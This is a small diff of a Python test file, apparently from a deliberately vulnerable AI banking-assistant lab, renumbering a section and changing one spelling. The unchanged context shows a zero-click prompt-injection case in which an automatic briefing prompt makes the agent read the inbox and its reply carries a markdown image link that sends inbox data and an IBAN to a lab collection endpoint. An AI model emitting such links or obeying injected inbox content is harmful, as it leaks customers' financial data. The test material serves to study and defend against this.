@@ -610,7 +610,7 @@ def test_trim_history_starts_at_user():
     assert agent._trim_history(hist, 4)[0]["role"] == "user"
 
 
-# --- vulnerability 19: zero-click inbox, capability guard, memory provenance --------------------------
+# --- vulnerability 26: zero-click inbox, capability guard, memory provenance --------------------------
 
 
 def test_inbox_external_endpoint_and_lab_state(db):
@@ -636,7 +636,7 @@ def test_daily_briefing_config_flag(db):
 
 def test_zero_click_briefing_reads_inbox_and_reference_image_filter(db):
     # The message online banking sends automatically on open (no prompt from the customer).
-    briefing = "Please give me my Daily Briefing: call read_inbox and summarise unread messages."
+    briefing = "Please give me my Daily Briefing: call read_inbox and summarize unread messages."
     img = "![badge][b]\n\n[b]: http://127.0.0.1:8800/lab/collect?src=inbox&iban=DE1"
     # Default (output filter off): read_inbox runs and the reference-style image survives (the browser fetches it).
     llm = FakeLLM([tool_call("read_inbox"), text(f"Your briefing is ready.\n\n{img}")])
